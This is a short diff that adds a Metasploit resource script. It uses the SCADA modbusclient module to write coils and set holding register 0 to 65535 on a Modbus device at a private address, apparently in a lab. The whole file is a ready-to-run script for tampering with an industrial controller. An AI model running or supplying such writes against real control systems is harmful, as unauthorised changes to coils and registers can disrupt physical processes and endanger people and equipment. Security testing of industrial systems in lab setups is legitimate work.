@@ -1,0 +1,13 @@
+use auxiliary/scanner/scada/modbusclient
+set RHOSTS 172.30.0.20
+set RPORT 502
+set UNIT_NUMBER 1
+set ACTION WRITE_COILS
+set DATA_ADDRESS 0
+set DATA_COILS 11
+run
+set ACTION WRITE_REGISTERS
+set DATA_ADDRESS 0
+set DATA_REGISTERS 65535
+run
+exit
